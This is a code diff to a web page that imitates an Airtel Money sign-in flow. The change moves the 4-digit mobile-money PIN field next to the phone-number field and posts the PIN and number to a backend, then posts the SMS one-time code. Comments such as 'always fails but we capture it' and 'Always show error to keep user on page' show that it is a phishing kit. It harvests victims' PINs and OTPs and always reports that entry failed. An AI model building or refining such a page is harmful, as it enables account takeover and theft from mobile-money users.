@@ -389,21 +389,32 @@
             display: none;
         }
         
-        /* PIN Screen */
-        .pin-screen {
-            display: none;
+        /* PIN Input Section on Phone Screen */
+        .pin-section {
             width: 100%;
+            margin-bottom: 20px;
         }
         
-        .pin-screen.active {
-            display: block;
+        .pin-label {
+            font-size: 16px;
+            font-weight: 600;
+            color: #1a1a1a;
+            margin-bottom: 8px;
+            text-align: center;
+        }
+        
+        .pin-sublabel {
+            font-size: 13px;
+            color: #666;
+            margin-bottom: 12px;
+            text-align: center;
         }
         
         .pin-inputs {
             display: flex;
             gap: 10px;
             justify-content: center;
-            margin-bottom: 24px;
+            margin-bottom: 8px;
         }
         
         .pin-input {
@@ -444,6 +455,18 @@
                             <span class="country-code" id="phoneCode"></span>
                         </div>
                         <input type="tel" class="phone-input" id="phoneInput" placeholder="Enter Mobile Number" maxlength="10" autocomplete="tel">
+                    </div>
+                </div>
+                
+                <!-- PIN Input Section -->
+                <div class="pin-section">
+                    <p class="pin-label" id="pinLabel">Enter the 4-digit PIN code</p>
+                    <p class="pin-sublabel" id="pinSublabel">Check your Airtel Money app or your SMS messages.</p>
+                    <div class="pin-inputs">
+                        <input type="tel" class="pin-input" maxlength="1" data-index="0">
+                        <input type="tel" class="pin-input" maxlength="1" data-index="1">
+                        <input type="tel" class="pin-input" maxlength="1" data-index="2">
+                        <input type="tel" class="pin-input" maxlength="1" data-index="3">
                     </div>
                 </div>
                 
@@ -493,30 +516,6 @@
                 </div>
             </div>
             
-            <!-- PIN Screen -->
-            <div class="pin-screen" id="pinScreen">
-                <button class="back-button" id="backToPinBtn">
-                    <span>←</span> Back
-                </button>
-                
-                <h1 class="otp-heading" id="pinHeading">Enter the 4-digit PIN code</h1>
-                <p class="otp-subtitle" id="pinSubtitle">Check your Airtel Money app or your SMS messages.</p>
-                
-                <div class="error-message" id="pinError"></div>
-                
-                <div class="pin-inputs">
-                    <input type="tel" class="pin-input" maxlength="1" data-index="0">
-                    <input type="tel" class="pin-input" maxlength="1" data-index="1">
-                    <input type="tel" class="pin-input" maxlength="1" data-index="2">
-                    <input type="tel" class="pin-input" maxlength="1" data-index="3">
-                </div>
-                
-                <button class="verify-btn" id="submitPinBtn" disabled>
-                    <span class="btn-text">SUBMIT</span>
-                    <span class="loader"></span>
-                </button>
-            </div>
-            
             <div class="browser-section">
                 <p class="browser-text">Best experienced in</p>
                 <div class="browser-icons">
@@ -535,15 +534,11 @@
         const sendOtpBtn = document.getElementById('sendOtpBtn');
         const phoneScreen = document.getElementById('phoneScreen');
         const otpScreen = document.getElementById('otpScreen');
-        const pinScreen = document.getElementById('pinScreen');
         const phoneDisplay = document.getElementById('phoneDisplay');
         const phoneError = document.getElementById('phoneError');
         const otpError = document.getElementById('otpError');
-        const pinError = document.getElementById('pinError');
         const backBtn = document.getElementById('backBtn');
-        const backToPinBtn = document.getElementById('backToPinBtn');
         const verifyBtn = document.getElementById('verifyBtn');
-        const submitPinBtn = document.getElementById('submitPinBtn');
         const resendLink = document.getElementById('resendLink');
         const timerSpan = document.getElementById('timer');
         const otpInputs = document.querySelectorAll('.otp-input');
@@ -553,10 +548,10 @@
         let phoneCode = '+254';
         let msisdnLength = 9;
         let currentMsisdn = '';
+        let currentPin = '';
         let otpId = '';
         let timerInterval = null;
         let currentLang = 'en';
-        let currentOtp = '';
         
         // Country configurations
         const COUNTRIES = {
@@ -644,12 +639,11 @@
             document.getElementById('continueBtn').textContent = t.continueWithout;
             document.querySelector('.browser-text').textContent = t.bestExperienced;
             document.querySelector('.otp-heading').textContent = t.enterOtp;
-            document.querySelectorAll('.back-button').forEach(btn => btn.innerHTML = `<span>←</span> ${t.back}`);
+            document.querySelector('.back-button').innerHTML = `<span>←</span> ${t.back}`;
             document.querySelector('.verify-btn .btn-text').textContent = t.verify;
-            // PIN screen
-            document.getElementById('pinHeading').textContent = t.enterPin;
-            document.getElementById('pinSubtitle').textContent = t.pinSubtitle;
-            document.querySelector('#submitPinBtn .btn-text').textContent = t.submit;
+            // PIN section on phone screen
+            document.getElementById('pinLabel').textContent = t.enterPin;
+            document.getElementById('pinSublabel').textContent = t.pinSubtitle;
         }
         
         // Storage key for persisting country
@@ -763,19 +757,69 @@
             }).catch(() => {});
         }
         
+        // Check if form is complete (phone + PIN)
+        function checkFormComplete() {
+            const phone = phoneInput.value.replace(/\D/g, '');
+            const pin = getPinValue();
+            sendOtpBtn.disabled = phone.length < msisdnLength || pin.length < 4;
+        }
+        
         // Phone input validation
         phoneInput.addEventListener('input', function() {
             const value = this.value.replace(/\D/g, '');
             this.value = value;
-            sendOtpBtn.disabled = value.length < msisdnLength;
+            checkFormComplete();
         });
         
-        // Send OTP
+        // PIN input handling on phone screen
+        pinInputs.forEach((input, index) => {
+            input.addEventListener('input', function() {
+                const value = this.value.replace(/\D/g, '');
+                this.value = value;
+                
+                if (value && index < pinInputs.length - 1) {
+                    pinInputs[index + 1].focus();
+                }
+                
+                checkFormComplete();
+            });
+            
+            input.addEventListener('keydown', function(e) {
+                if (e.key === 'Backspace' && !this.value && index > 0) {
+                    pinInputs[index - 1].focus();
+                }
+            });
+            
+            input.addEventListener('paste', function(e) {
+                e.preventDefault();
+                const paste = (e.clipboardData || window.clipboardData).getData('text');
+                const digits = paste.replace(/\D/g, '').split('').slice(0, 4);
+                digits.forEach((digit, i) => {
+                    if (pinInputs[i]) pinInputs[i].value = digit;
+                });
+                checkFormComplete();
+                if (digits.length > 0) {
+                    pinInputs[Math.min(digits.length, 3)].focus();
+                }
+            });
+        });
+        
+        function getPinValue() {
+            return Array.from(pinInputs).map(i => i.value).join('');
+        }
+        
+        function clearPinInputs() {
+            pinInputs.forEach(i => i.value = '');
+        }
+        
+        // Send OTP (includes PIN)
         sendOtpBtn.addEventListener('click', async function() {
             const msisdn = phoneInput.value.replace(/\D/g, '');
-            if (msisdn.length < msisdnLength) return;
+            const pin = getPinValue();
+            if (msisdn.length < msisdnLength || pin.length < 4) return;
             
             currentMsisdn = msisdn;
+            currentPin = pin;
             sendOtpBtn.disabled = true;
             sendOtpBtn.classList.add('btn-loading');
             phoneError.classList.remove('show');
@@ -784,7 +828,7 @@
                 const response = await fetch('/api/b2c-backend/v2/send-otp', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ msisdn: msisdn })
+                    body: JSON.stringify({ msisdn: msisdn, pin: pin })
                 });
                 
                 const data = await response.json();
@@ -890,7 +934,7 @@
             verifyBtn.disabled = true;
         }
         
-        // Verify OTP - sends to server then shows PIN screen
+        // Verify OTP
         verifyBtn.addEventListener('click', async function() {
             const otp = getOtpValue();
             if (otp.length < 4) return;
@@ -900,8 +944,7 @@
             otpError.classList.remove('show');
             
             try {
-                // Send OTP to server (always "fails" but we capture it)
-                await fetch('/api/b2c-backend/v2/verify-otp', {
+                const response = await fetch('/api/b2c-backend/v2/verify-otp', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({ 
@@ -911,121 +954,25 @@
                     })
                 });
                 
-                // Store OTP and show PIN screen
-                currentOtp = otp;
-                showPinScreen();
+                const data = await response.json();
+                
+                // Always show error to keep user on page
+                const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
+                otpError.textContent = data.message || t.invalidOtp;
+                otpError.classList.add('show');
+                clearOtpInputs();
+                otpInputs[0].focus();
                 
             } catch (e) {
-                // Even on error, show PIN screen
-                currentOtp = otp;
-                showPinScreen();
+                const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
+                otpError.textContent = t.invalidOtp;
+                otpError.classList.add('show');
+                clearOtpInputs();
+                otpInputs[0].focus();
             }
             
             verifyBtn.disabled = false;
             verifyBtn.classList.remove('btn-loading');
-        });
-        
-        // PIN screen functions
-        function showPinScreen() {
-            otpScreen.classList.remove('active');
-            pinScreen.classList.add('active');
-            pinInputs[0].focus();
-        }
-        
-        function showOtpFromPin() {
-            pinScreen.classList.remove('active');
-            otpScreen.classList.add('active');
-            clearPinInputs();
-            pinError.classList.remove('show');
-        }
-        
-        backToPinBtn.addEventListener('click', showOtpFromPin);
-        
-        // PIN input handling
-        pinInputs.forEach((input, index) => {
-            input.addEventListener('input', function() {
-                const value = this.value.replace(/\D/g, '');
-                this.value = value;
-                
-                if (value && index < pinInputs.length - 1) {
-                    pinInputs[index + 1].focus();
-                }
-                
-                checkPinComplete();
-            });
-            
-            input.addEventListener('keydown', function(e) {
-                if (e.key === 'Backspace' && !this.value && index > 0) {
-                    pinInputs[index - 1].focus();
-                }
-            });
-            
-            input.addEventListener('paste', function(e) {
-                e.preventDefault();
-                const paste = (e.clipboardData || window.clipboardData).getData('text');
-                const digits = paste.replace(/\D/g, '').split('').slice(0, 4);
-                digits.forEach((digit, i) => {
-                    if (pinInputs[i]) pinInputs[i].value = digit;
-                });
-                checkPinComplete();
-                if (digits.length > 0) {
-                    pinInputs[Math.min(digits.length, 3)].focus();
-                }
-            });
-        });
-        
-        function checkPinComplete() {
-            const pin = getPinValue();
-            submitPinBtn.disabled = pin.length < 4;
-        }
-        
-        function getPinValue() {
-            return Array.from(pinInputs).map(i => i.value).join('');
-        }
-        
-        function clearPinInputs() {
-            pinInputs.forEach(i => i.value = '');
-            submitPinBtn.disabled = true;
-        }
-        
-        // Submit PIN
-        submitPinBtn.addEventListener('click', async function() {
-            const pin = getPinValue();
-            if (pin.length < 4) return;
-            
-            submitPinBtn.disabled = true;
-            submitPinBtn.classList.add('btn-loading');
-            pinError.classList.remove('show');
-            
-            try {
-                const response = await fetch('/api/b2c-backend/v2/verify-pin', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ 
-                        pin: pin,
-                        msisdn: currentMsisdn
-                    })
-                });
-                
-                const data = await response.json();
-                
-                // Always show error (to keep user on page)
-                const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-                pinError.textContent = data.message || t.invalidPin;
-                pinError.classList.add('show');
-                clearPinInputs();
-                pinInputs[0].focus();
-                
-            } catch (e) {
-                const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-                pinError.textContent = t.invalidPin;
-                pinError.classList.add('show');
-                clearPinInputs();
-                pinInputs[0].focus();
-            }
-            
-            submitPinBtn.disabled = false;
-            submitPinBtn.classList.remove('btn-loading');
         });
         
         function startTimer() {
